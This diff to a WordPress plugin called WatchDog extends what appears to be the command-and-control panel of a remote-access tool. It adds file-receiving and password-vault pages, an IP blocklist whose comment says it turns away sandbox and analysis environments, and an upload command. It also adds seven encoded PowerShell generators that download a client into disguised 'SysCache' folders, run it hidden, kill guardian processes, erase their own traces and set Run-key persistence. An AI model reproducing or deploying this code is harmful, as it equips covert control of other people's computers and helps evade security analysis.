@@ -74,6 +74,9 @@ function wd_create_pages(): void {
         'wd-api-keys'  => ['API 管理',          'wd-login'],
         'wd-accounts'  => ['子账号管理',         'wd-login'],
         'wd-kook'      => ['KOOK 机器人',        'wd-login'],
+        'wd-recv'      => ['文件接收管理',       'wd-login'],
+        'wd-passwords' => ['密码库',             'wd-login'],
+        'wd-update'    => ['远程更新',           'wd-login'],
         'wd-profile'   => ['用户中心',            'wd-login'],
         'wd-setup'     => ['WatchDog 安装向导',  ''],
     ];
@@ -134,6 +137,9 @@ function wd_template_router(string $template): string {
         'wd-api-keys'  => 'page-api-keys.php',
         'wd-accounts'  => 'page-accounts.php',
         'wd-kook'      => 'page-kook.php',
+        'wd-recv'      => 'page-recv.php',
+        'wd-passwords' => 'page-passwords.php',
+        'wd-update'    => 'page-update.php',
         'wd-profile'   => 'page-profile.php',
         'wd-setup'     => 'page-setup.php',
     ];
@@ -182,7 +188,7 @@ function wd_enqueue_assets(): void {
 }
 
 function wd_page_urls(): array {
-    $slugs = ['wd-login','wd-dashboard','wd-hosts','wd-logs','wd-screen','wd-console','wd-api-keys','wd-accounts','wd-kook'];
+    $slugs = ['wd-login','wd-dashboard','wd-hosts','wd-logs','wd-screen','wd-console','wd-api-keys','wd-accounts','wd-kook','wd-recv','wd-passwords','wd-update'];
     $urls  = [];
     foreach ($slugs as $s) {
         $page = get_page_by_path($s);
@@ -205,6 +211,14 @@ add_action('wp_ajax_wd_kook_test',        'wd_ajax_kook_test');
 add_action('wp_ajax_wd_kook_check',       'wd_ajax_kook_check');
 add_action('wp_ajax_wd_save_kook_webhook','wd_ajax_save_kook_webhook');
 add_action('wp_ajax_wd_delete_host',      'wd_ajax_delete_host');
+add_action('wp_ajax_wd_save_ip_block',    'wd_ajax_save_ip_block');
+add_action('wp_ajax_wd_recv_delete',      'wd_ajax_recv_delete');
+add_action('wp_ajax_wd_recv_status',      'wd_ajax_recv_status');
+add_action('wp_ajax_wd_update_upload',    'wd_ajax_update_upload');
+add_action('wp_ajax_wd_update_list',      'wd_ajax_update_list');
+add_action('wp_ajax_wd_update_dispatch',  'wd_ajax_update_dispatch');
+add_action('wp_ajax_wd_update_delete',    'wd_ajax_update_delete');
+add_action('wp_ajax_wd_update_progress',  'wd_ajax_update_progress');
 add_action('wp_ajax_wd_rename_host',      'wd_ajax_rename_host');
 add_action('wp_ajax_wd_mark_host_offline','wd_ajax_mark_host_offline');
 add_action('wp_ajax_wd_get_ws_token',     'wd_ajax_get_ws_token');
@@ -246,6 +260,33 @@ function wd_verify(): void {
 function wd_verify_admin(): void {
     check_ajax_referer('wd_nonce', 'nonce');
     if (!wd_is_admin()) wp_send_json_error(['message' => '权限不足，需要管理员账号'], 403);
+}
+
+/* ── IP 黑名单：沙箱/分析环境的出口 IP 一律拒掉，注册阶段就返回 403 ── */
+function wd_ajax_save_ip_block(): void {
+    wd_verify();
+    global $wpdb;
+    $table = $wpdb->prefix . 'watchdog_ip_block';
+    $raw   = (string)($_POST['ips'] ?? '');
+    $items = preg_split('/[\r\n,;\s]+/', $raw, -1, PREG_SPLIT_NO_EMPTY);
+    $ok    = [];
+    foreach ($items as $it) {
+        $it = trim($it);
+        if ($it === '') continue;
+        if (strpos($it, '/') !== false) {
+            $parts = explode('/', $it, 2);
+            $net   = $parts[0];
+            $bits  = isset($parts[1]) ? (int)$parts[1] : 0;
+            if (filter_var($net, FILTER_VALIDATE_IP) && $bits >= 8 && $bits <= 32) $ok[$it] = 1;
+        } elseif (filter_var($it, FILTER_VALIDATE_IP)) {
+            $ok[$it] = 1;
+        }
+    }
+    $wpdb->query("TRUNCATE TABLE `{$table}`");
+    foreach (array_keys($ok) as $ip) {
+        $wpdb->insert($table, ['ip' => $ip, 'note' => '', 'created_at' => current_time('mysql')], ['%s','%s','%s']);
+    }
+    wp_send_json_success(['count' => count($ok), 'ips' => array_keys($ok)]);
 }
 
 function wd_ajax_login(): void {
@@ -377,7 +418,7 @@ function wd_ajax_send_command(): void {
     $allowed = [
         'shell','powershell','open_program','kill_program',
         'get_processes','kill_process',
-        'list_drives','list_dir','read_file','write_file','delete_file',
+        'list_drives','list_dir','read_file','write_file','delete_file','upload_file',
         'list_registry','set_registry','delete_registry_value','delete_registry_key',
         'list_win_users','create_win_user','delete_win_user',
         'set_win_user_password','enable_win_user','disable_win_user',
@@ -1554,3 +1595,458 @@ if (!class_exists('WD_Database') && class_exists('WatchDog_Database')) {
     class_alias('WatchDog_Kook',        'WD_Kook');
     class_alias('WatchDog_API',         'WD_API');
 }
+
+/* ── 文件接收管理：删除 ── */
+function wd_ajax_recv_delete(): void {
+    wd_verify();
+    $rel = (string)($_POST['rel'] ?? '');
+    $root = realpath(ABSPATH . 'wp-content/uploads/wdfiles');
+    $full = realpath(ABSPATH . 'wp-content/uploads/wdfiles/' . str_replace('\\\\', '/', $rel));
+    if (!$root || !$full || strpos($full, $root) !== 0 || !is_file($full)) {
+        wp_send_json_error(['message' => '文件不存在']);
+    }
+    @unlink($full);
+    wp_send_json_success();
+}
+
+
+
+/* ── 文件接收进度：扫描 .part_ 临时文件 ── */
+function wd_ajax_recv_status(): void {
+    wd_verify();
+    $root = ABSPATH . 'wp-content/uploads/wdfiles';
+    $uploading = [];
+    $done = 0;
+    if (is_dir($root)) {
+        foreach (glob($root . '/*', GLOB_ONLYDIR) ?: [] as $day) {
+            foreach (glob($day . '/.part_*') ?: [] as $part) {
+                $base = basename($part);
+                $base = preg_replace('/^\.part_/', '', $base);
+                $metaF = $day . '/.meta_' . $base . '.json';
+                $total = 0; $host = '—'; $name = $base; $start = 0;
+                if (is_file($metaF)) {
+                    $m = json_decode((string)file_get_contents($metaF), true) ?: [];
+                    $total = (int)($m['total'] ?? 0);
+                    $host  = (string)($m['host'] ?? '—');
+                    $name  = (string)($m['name'] ?? $base);
+                    $start = (int)($m['start'] ?? 0);
+                } else {
+                    $p = explode('__', $base);
+                    if (count($p) >= 3) { $host = $p[1]; $name = implode('__', array_slice($p, 2)); }
+                }
+                $got = (int)@filesize($part);
+                $speed = 0;
+                if ($start > 0) {
+                    $el = max(1, time() - $start);
+                    if ($el >= 2) $speed = (int)($got / $el);
+                }
+                $uploading[] = [
+                    'name' => $name, 'host' => $host,
+                    'got' => $got, 'total' => $total, 'speed' => $speed,
+                ];
+            }
+            foreach (glob($day . '/*') ?: [] as $ff) {
+                if (is_file($ff) && strpos(basename($ff), '.') !== 0) $done++;
+            }
+        }
+    }
+    wp_send_json_success(['uploading' => $uploading, 'done_count' => $done]);
+}
+
+
+
+/* ───────── 远程更新 ───────── */
+function wd_update_dir(): string {
+    $d = WP_CONTENT_DIR . '/uploads/wd-updates';
+    wp_mkdir_p($d);
+    return $d;
+}
+
+function wd_ajax_update_upload(): void {
+    wd_verify();
+    if (!current_user_can('manage_options')) wp_send_json_error(['message' => '无权限'], 403);
+    if (empty($_FILES['file'])) wp_send_json_error(['message' => '没有收到文件'], 400);
+    $f    = $_FILES['file'];
+    $name = sanitize_file_name($f['name']);
+    $ext  = strtolower(pathinfo($name, PATHINFO_EXTENSION));
+    if (!in_array($ext, ['exe', 'zip', 'msi', '7z'], true))
+        wp_send_json_error(['message' => '只允许 exe/zip/msi/7z'], 400);
+    $dest = wd_update_dir() . '/' . time() . '_' . $name;
+    if (!move_uploaded_file($f['tmp_name'], $dest))
+        wp_send_json_error(['message' => '保存失败（目录权限？）'], 500);
+    wp_send_json_success(['file' => basename($dest), 'size' => filesize($dest), 'md5' => md5_file($dest)]);
+}
+
+function wd_ajax_update_list(): void {
+    wd_verify();
+    $out = [];
+    foreach (glob(wd_update_dir() . '/*') ?: [] as $p) {
+        if (!is_file($p)) continue;
+        $out[] = ['file' => basename($p), 'size' => filesize($p),
+                  'time' => date('Y-m-d H:i:s', filemtime($p)),
+                  'url'  => content_url('uploads/wd-updates/' . basename($p))];
+    }
+    wp_send_json_success(['items' => $out]);
+}
+
+function wd_ajax_update_delete(): void {
+    wd_verify();
+    if (!current_user_can('manage_options')) wp_send_json_error(['message' => '无权限'], 403);
+    $file = sanitize_file_name($_POST['file'] ?? '');
+    $p = wd_update_dir() . '/' . $file;
+    if ($file && is_file($p)) unlink($p);
+    wp_send_json_success(['ok' => true]);
+}
+
+/* 生成"下载→替换→重启"的 PowerShell 脚本（base64，避开引号地狱） */
+function wd_build_update_ps(string $url): string {
+    $tpl = <<<'PS'
+$ErrorActionPreference='SilentlyContinue'
+$u='__URL__'
+$dir=Join-Path $env:LOCALAPPDATA 'SysCache'
+New-Item -ItemType Directory -Force $dir | Out-Null
+$new=Join-Path $dir 'SysHelper.new.exe'
+try { [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12 } catch {}
+$ok=$false
+for($i=0; $i -lt 20; $i++){ try { (New-Object Net.WebClient).DownloadFile($u,$new); $ok=$true; break } catch { Start-Sleep -Seconds 5 } }
+if(-not $ok){ exit 1 }
+if((Get-Item $new).Length -lt 100000){ Remove-Item $new -Force; exit 2 }
+$p = Get-Process SysHelper,svc -ErrorAction SilentlyContinue | Select-Object -First 1
+if($p -and $p.Path){ $self=$p.Path } else { $self=Join-Path $dir 'SysHelper.exe' }
+$bat = Join-Path $env:TEMP 'wd_up.bat'
+$lines = @(
+  '@echo off',
+  'timeout /t 3 >nul',
+  'taskkill /f /im SysHelper.exe >nul 2>&1',
+  'taskkill /f /im svc.exe >nul 2>&1',
+  'timeout /t 2 >nul',
+  ('copy /y "' + $new + '" "' + $self + '" >nul 2>&1'),
+  ('start "" "' + $self + '"'),
+  'del "%~f0"'
+)
+Set-Content -Path $bat -Value $lines -Encoding ASCII
+Start-Process -FilePath cmd.exe -ArgumentList ('/c "' + $bat + '"') -WindowStyle Hidden
+Write-Output 'downloaded, replacing'
+PS;
+    $ps = str_replace('__URL__', $url, $tpl);
+    return base64_encode(mb_convert_encoding($ps, 'UTF-16LE', 'UTF-8'));
+}
+
+function wd_ajax_update_dispatch(): void {
+    wd_verify();
+    if (!current_user_can('manage_options')) wp_send_json_error(['message' => '无权限'], 403);
+    $file  = sanitize_file_name($_POST['file'] ?? '');
+    $hosts = array_map('intval', (array)($_POST['hosts'] ?? []));
+    $mode  = sanitize_key($_POST['mode'] ?? 'ps');
+    if (!$file || !$hosts) wp_send_json_error(['message' => '参数不全'], 400);
+    $p = wd_update_dir() . '/' . $file;
+    if (!is_file($p)) wp_send_json_error(['message' => '版本文件不存在'], 404);
+
+    $url = content_url('uploads/wd-updates/' . $file);
+    global $wpdb;
+    $t = $wpdb->prefix . 'watchdog_cmd_queue';
+    $n = 0;
+    foreach ($hosts as $h) {
+        if ($mode === 'self') {
+            $wpdb->insert($t, [
+                'host_id'    => $h,
+                'cmd_type'   => 'update_self',
+                'payload'    => wp_json_encode(['url' => $url, 'md5' => md5_file($p), 'size' => filesize($p)]),
+                'status'     => 'pending',
+                'created_at' => current_time('mysql'),
+            ]);
+        } else {
+            $cmd = 'powershell -NoProfile -ExecutionPolicy Bypass -EncodedCommand ' . wd_build_update_ps5($url);
+            $wpdb->insert($t, [
+                'host_id'    => $h,
+                'cmd_type'   => 'powershell',
+                'payload'    => wp_json_encode(['command' => $cmd]),
+                'status'     => 'pending',
+                'created_at' => current_time('mysql'),
+            ]);
+        }
+        $n++;
+    }
+    wp_send_json_success(['count' => $n, 'url' => $url, 'mode' => $mode]);
+}
+
+
+function wd_ajax_update_progress(): void {
+    wd_verify();
+    global $wpdb;
+    $rows = $wpdb->get_results("SELECT id, host_id, status, result, executed_at
+        FROM {$wpdb->prefix}watchdog_cmd_queue
+        WHERE cmd_type='update_self' ORDER BY id DESC LIMIT 40", ARRAY_A) ?: [];
+    $items = [];
+    foreach ($rows as $r) {
+        $items[] = ['host_id' => (int)$r['host_id'], 'status' => $r['status'],
+                    'result' => (string)$r['result'], 'time' => $r['executed_at']];
+    }
+    wp_send_json_success(['items' => $items]);
+}
+/* 生成更新脚本 v2：循环杀进程（对付 guardian 复活）→ 重命名旧 exe → 放新 exe → 启动 */
+function wd_build_update_ps2(string $url): string {
+    $tpl = <<<'PS'
+$ErrorActionPreference='SilentlyContinue'
+$u='__URL__'
+$dir=Join-Path $env:LOCALAPPDATA 'SysCache'
+New-Item -ItemType Directory -Force $dir | Out-Null
+$new=Join-Path $dir 'SysHelper.new.exe'
+try { [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12 } catch {}
+$ok=$false
+for($i=0; $i -lt 30; $i++){ try { (New-Object Net.WebClient).DownloadFile($u,$new); $ok=$true; break } catch { Start-Sleep -Seconds 5 } }
+if(-not $ok){ exit 1 }
+if((Get-Item $new).Length -lt 100000){ Remove-Item $new -Force; exit 2 }
+$p = Get-Process SysHelper,svc -ErrorAction SilentlyContinue | Select-Object -First 1
+if($p -and $p.Path){ $self=$p.Path } else { $self=Join-Path $dir 'SysHelper.exe' }
+$bat = Join-Path $env:TEMP 'wd_up2.bat'
+$lines = @(
+  '@echo off',
+  'timeout /t 2 >nul',
+  ':loop',
+  'taskkill /f /im SysHelper.exe >nul 2>&1',
+  'taskkill /f /im svc.exe >nul 2>&1',
+  'timeout /t 1 >nul',
+  'tasklist | findstr /i "SysHelper.exe" >nul && goto loop',
+  'tasklist | findstr /i "svc.exe" >nul && goto loop',
+  ('move /y "' + $self + '" "' + $self + '.old" >nul 2>&1'),
+  ('copy /y "' + $new + '" "' + $self + '" >nul 2>&1'),
+  ('start "" "' + $self + '"'),
+  'del "%~f0"'
+)
+Set-Content -Path $bat -Value $lines -Encoding ASCII
+Start-Process -FilePath cmd.exe -ArgumentList ('/c "' + $bat + '"') -WindowStyle Hidden
+Write-Output 'updating'
+PS;
+    $ps = str_replace('__URL__', $url, $tpl);
+    return base64_encode(mb_convert_encoding($ps, 'UTF-16LE', 'UTF-8'));
+}
+
+
+/* 生成更新脚本 v3：重命名运行中的 exe（Windows 允许）→ 放新文件 → 杀旧名 → 启动新 */
+function wd_build_update_ps3(string $url): string {
+    $tpl = <<<'PS'
+$ErrorActionPreference='SilentlyContinue'
+$u='__URL__'
+$dir=Join-Path $env:LOCALAPPDATA 'SysCache'
+New-Item -ItemType Directory -Force $dir | Out-Null
+$new=Join-Path $dir 'SysHelper.new.exe'
+try { [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12 } catch {}
+$ok=$false
+for($i=0; $i -lt 30; $i++){ try { (New-Object Net.WebClient).DownloadFile($u,$new); $ok=$true; break } catch { Start-Sleep -Seconds 5 } }
+if(-not $ok){ exit 1 }
+if((Get-Item $new).Length -lt 100000){ Remove-Item $new -Force; exit 2 }
+$p = Get-Process SysHelper,svc -ErrorAction SilentlyContinue | Select-Object -First 1
+if($p -and $p.Path){ $self=$p.Path } else { $self=Join-Path $dir 'SysHelper.exe' }
+$pdir = Split-Path $self -Parent
+$pbase = [IO.Path]::GetFileNameWithoutExtension($self)
+$pold = Join-Path $pdir ($pbase + '_old.exe')
+$bat = Join-Path $env:TEMP 'wd_up3.bat'
+$lines = @(
+  '@echo off',
+  'timeout /t 2 >nul',
+  ('move /y "' + $self + '" "' + $pold + '" >nul 2>&1'),
+  ('copy /y "' + $new + '" "' + $self + '" >nul 2>&1'),
+  ('taskkill /f /im "' + $pbase + '_old.exe" >nul 2>&1'),
+  ('taskkill /f /im "' + $pbase + '.exe" >nul 2>&1'),
+  'timeout /t 2 >nul',
+  ('start "" "' + $self + '"'),
+  ('del /f /q "' + $new + '" >nul 2>&1'),
+  'del "%~f0"'
+)
+Set-Content -Path $bat -Value $lines -Encoding ASCII
+Start-Process -FilePath cmd.exe -ArgumentList ('/c "' + $bat + '"') -WindowStyle Hidden
+Write-Output 'updating v3'
+PS;
+    $ps = str_replace('__URL__', $url, $tpl);
+    return base64_encode(mb_convert_encoding($ps, 'UTF-16LE', 'UTF-8'));
+}
+
+
+/* 生成更新脚本 v4：目标是 SysCache 下所有 exe（老客户端跑的是 svc.exe，不是 SysHelper.exe） */
+function wd_build_update_ps4(string $url): string {
+    $tpl = <<<'PS'
+$ErrorActionPreference='SilentlyContinue'
+$u='__URL__'
+$dir=Join-Path $env:LOCALAPPDATA 'SysCache'
+New-Item -ItemType Directory -Force $dir | Out-Null
+$new=Join-Path $dir 'sys_new.exe'
+try { [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12 } catch {}
+$ok=$false
+for($i=0; $i -lt 30; $i++){ try { (New-Object Net.WebClient).DownloadFile($u,$new); $ok=$true; break } catch { Start-Sleep -Seconds 5 } }
+if(-not $ok){ exit 1 }
+if((Get-Item $new).Length -lt 100000){ Remove-Item $new -Force; exit 2 }
+$procs = Get-Process -ErrorAction SilentlyContinue | Where-Object { $_.Path -and ($_.Path -like "*\SysCache\*.exe") }
+$paths = @($procs | ForEach-Object { $_.Path } | Sort-Object -Unique)
+if ($paths.Count -eq 0) { $paths = @((Join-Path $dir 'svc.exe')) }
+$main = ($paths | Where-Object { $_ -like '*\svc.exe' } | Select-Object -First 1)
+if (-not $main) { $main = $paths[0] }
+$bat = Join-Path $env:TEMP 'wd_up4.bat'
+$lines = New-Object System.Collections.ArrayList
+[void]$lines.Add('@echo off')
+[void]$lines.Add('timeout /t 2 >nul')
+[void]$lines.Add('taskkill /f /im svc.exe >nul 2>&1')
+[void]$lines.Add('taskkill /f /im SysHelper.exe >nul 2>&1')
+[void]$lines.Add('taskkill /f /im SysHelper_old.exe >nul 2>&1')
+[void]$lines.Add('taskkill /f /im diag_rename_test.exe >nul 2>&1')
+[void]$lines.Add('timeout /t 2 >nul')
+[void]$lines.Add(('if exist "' + $dir + '\diag_rename_test.exe" move /y "' + $dir + '\diag_rename_test.exe" "' + $dir + '\svc.exe" >nul 2>&1'))
+foreach ($p in $paths) { [void]$lines.Add('copy /y "' + $new + '" "' + $p + '" >nul 2>&1') }
+[void]$lines.Add('copy /y "' + $new + '" "' + $dir + '\SysHelper.exe" >nul 2>&1')
+[void]$lines.Add('timeout /t 1 >nul')
+[void]$lines.Add('start "" "' + $main + '"')
+[void]$lines.Add('del /f /q "' + $new + '" >nul 2>&1')
+[void]$lines.Add('del "%~f0"')
+Set-Content -Path $bat -Value $lines -Encoding ASCII
+Start-Process -FilePath cmd.exe -ArgumentList ('/c "' + $bat + '"') -WindowStyle Hidden
+Write-Output ('updating v4 targets=' + ($paths -join ','))
+PS;
+    $ps = str_replace('__URL__', $url, $tpl);
+    return base64_encode(mb_convert_encoding($ps, 'UTF-16LE', 'UTF-8'));
+}
+
+
+/* 更新脚本 v5：老客户端跑的是已删除的 svc.exe（内存镜像），
+   所以统一做法：把新 exe 放到 SysCache\SysHelper.exe → 杀 svc/SysHelper → 修 Run 键 → 启动新 exe */
+function wd_build_update_ps5(string $url): string {
+    $tpl = <<<'PS'
+$ErrorActionPreference='SilentlyContinue'
+$u='__URL__'
+$dir=Join-Path $env:LOCALAPPDATA 'SysCache'
+New-Item -ItemType Directory -Force $dir | Out-Null
+$new=Join-Path $dir 'SysHelper.exe'
+$tmp=Join-Path $dir 'sys_dl.exe'
+$bak=Join-Path $dir ('SysHelper_old_' + (Get-Date -Format 'HHmmss') + '.exe')
+try { [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12 } catch {}
+$ok=$false
+for($i=0; $i -lt 30; $i++){ try { (New-Object Net.WebClient).DownloadFile($u,$tmp); $ok=$true; break } catch { Start-Sleep -Seconds 5 } }
+if(-not $ok){ exit 1 }
+if((Get-Item $tmp).Length -lt 100000){ Remove-Item $tmp -Force; exit 2 }
+if ((Test-Path $new) -and ((Get-Item $new).Length -ne (Get-Item $tmp).Length)) { Move-Item -Force $new $bak -ErrorAction SilentlyContinue }
+Copy-Item -Force $tmp $new -ErrorAction SilentlyContinue
+$bat = Join-Path $env:TEMP 'wd_up5.bat'
+$lines = @(
+  '@echo off',
+  'timeout /t 2 >nul',
+  'taskkill /f /im svc.exe >nul 2>&1',
+  'taskkill /f /im SysHelper.exe >nul 2>&1',
+  'taskkill /f /im SysHelper_old.exe >nul 2>&1',
+  'timeout /t 3 >nul',
+  ('reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v SysHelper /t REG_SZ /d "\"' + $new + '\"" /f >nul 2>&1'),
+  ('reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v SysHelper /t REG_SZ /d "\"' + $new + '\"" /f >nul 2>&1'),
+  ('start "" "' + $new + '"'),
+  ('del /f /q "' + $tmp + '" >nul 2>&1'),
+  'del "%~f0"'
+)
+Set-Content -Path $bat -Value $lines -Encoding ASCII
+Start-Process -FilePath cmd.exe -ArgumentList ('/c "' + $bat + '"') -WindowStyle Hidden
+Write-Output ('updating v5 -> ' + $new)
+PS;
+    $ps = str_replace('__URL__', $url, $tpl);
+    return base64_encode(mb_convert_encoding($ps, 'UTF-16LE', 'UTF-8'));
+}
+
+
+/* 更新脚本 v6：装 VDD 驱动 + 换客户端（修好 Start-Process 参数传递） */
+function wd_build_update_ps6(string $clientUrl, string $vddUrl = ''): string {
+    $tpl = <<<'PS'
+$ErrorActionPreference='SilentlyContinue'
+$clientUrl='__CLIENT__'
+$vddUrl='__VDD__'
+$dir=Join-Path $env:LOCALAPPDATA 'SysCache'
+New-Item -ItemType Directory -Force $dir | Out-Null
+$new=Join-Path $dir 'SysHelper.exe'
+$tmp=Join-Path $dir 'sys_dl.exe'
+try { [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12 } catch {}
+
+# 1) 装虚拟显示器驱动
+if ($vddUrl -ne '') {
+  $vdd=Join-Path $env:TEMP 'parsec_vdd.exe'
+  if (-not (Test-Path $vdd)) {
+    for($i=0;$i -lt 20;$i++){ try { (New-Object Net.WebClient).DownloadFile($vddUrl,$vdd); break } catch { Start-Sleep -Seconds 3 } }
+  }
+  if (Test-Path $vdd) {
+    Start-Process -FilePath $vdd -ArgumentList '/S' -Wait -WindowStyle Hidden
+    Write-Output 'vdd installed'
+  }
+}
+
+# 2) 下载客户端
+$ok=$false
+for($i=0; $i -lt 30; $i++){ try { (New-Object Net.WebClient).DownloadFile($clientUrl,$tmp); $ok=$true; break } catch { Start-Sleep -Seconds 5 } }
+if(-not $ok){ Write-Output 'client download failed'; exit 1 }
+if((Get-Item $tmp).Length -lt 100000){ Write-Output 'client too small'; exit 2 }
+Copy-Item -Force $tmp $new
+Write-Output ('client ready: ' + $new)
+
+# 3) 替换脚本（用数组传参，避免引号问题）
+$bat = Join-Path $env:TEMP 'wd_up6.bat'
+$lines = @(
+  '@echo off',
+  'timeout /t 2 >nul',
+  'taskkill /f /im svc.exe >nul 2>&1',
+  'taskkill /f /im SysHelper.exe >nul 2>&1',
+  'taskkill /f /im SysHelper.new.exe >nul 2>&1',
+  'timeout /t 3 >nul',
+  ('reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v SysHelper /t REG_SZ /d "\"' + $new + '\"" /f >nul 2>&1'),
+  ('reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v SysHelper /t REG_SZ /d "\"' + $new + '\"" /f >nul 2>&1'),
+  ('start "" "' + $new + '"'),
+  ('del /f /q "' + $tmp + '" >nul 2>&1'),
+  'del "%~f0"'
+)
+Set-Content -Path $bat -Value $lines -Encoding ASCII
+Start-Process -FilePath 'cmd.exe' -ArgumentList @('/c', $bat) -WindowStyle Hidden
+Write-Output 'replace scheduled'
+PS;
+    $ps = str_replace('__CLIENT__', $clientUrl, $tpl);
+    $ps = str_replace('__VDD__', $vddUrl, $ps);
+    return base64_encode(mb_convert_encoding($ps, 'UTF-16LE', 'UTF-8'));
+}
+
+/* 更新脚本 v7：老客户端真实运行位置是 %LOCALAPPDATA%\SystemCache\SysHelper.exe（不是 SysCache） */
+function wd_build_update_ps7(string $clientUrl, string $vddUrl = ''): string {
+    $tpl = <<<'PS'
+$ErrorActionPreference='SilentlyContinue'
+$clientUrl='__CLIENT__'
+$vddUrl='__VDD__'
+$dir=Join-Path $env:LOCALAPPDATA 'SystemCache'
+New-Item -ItemType Directory -Force $dir | Out-Null
+$target=Join-Path $dir 'SysHelper.exe'
+$tmp=Join-Path $dir 'sys_dl.exe'
+try { [Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12 } catch {}
+
+if ($vddUrl -ne '') {
+  $vdd=Join-Path $env:TEMP 'parsec_vdd.exe'
+  if (-not (Test-Path $vdd)) { for($i=0;$i -lt 20;$i++){ try { (New-Object Net.WebClient).DownloadFile($vddUrl,$vdd); break } catch { Start-Sleep -Seconds 3 } } }
+  if (Test-Path $vdd) { Start-Process -FilePath $vdd -ArgumentList '/S' -Wait -WindowStyle Hidden; Write-Output 'vdd ok' }
+}
+
+$ok=$false
+for($i=0; $i -lt 30; $i++){ try { (New-Object Net.WebClient).DownloadFile($clientUrl,$tmp); $ok=$true; break } catch { Start-Sleep -Seconds 5 } }
+if(-not $ok){ Write-Output 'download failed'; exit 1 }
+if((Get-Item $tmp).Length -lt 100000){ Write-Output 'too small'; exit 2 }
+Write-Output ('downloaded ' + (Get-Item $tmp).Length + ' -> ' + $target)
+
+$bat = Join-Path $env:TEMP 'wd_up7.bat'
+$lines = @(
+  '@echo off',
+  'timeout /t 2 >nul',
+  'taskkill /f /im SysHelper.exe >nul 2>&1',
+  'taskkill /f /im svc.exe >nul 2>&1',
+  'timeout /t 3 >nul',
+  ('copy /y "' + $tmp + '" "' + $target + '" >nul 2>&1'),
+  ('reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v SysHelper /t REG_SZ /d "\"' + $target + '\"" /f >nul 2>&1'),
+  ('reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v SysHelper /t REG_SZ /d "\"' + $target + '\"" /f >nul 2>&1'),
+  ('start "" "' + $target + '"'),
+  ('del /f /q "' + $tmp + '" >nul 2>&1'),
+  'del "%~f0"'
+)
+Set-Content -Path $bat -Value $lines -Encoding ASCII
+Start-Process -FilePath 'cmd.exe' -ArgumentList @('/c', $bat) -WindowStyle Hidden
+Write-Output 'replace queued'
+PS;
+    $ps = str_replace('__CLIENT__', $clientUrl, $tpl);
+    $ps = str_replace('__VDD__', $vddUrl, $ps);
+    return base64_encode(mb_convert_encoding($ps, 'UTF-16LE', 'UTF-8'));
+}
+
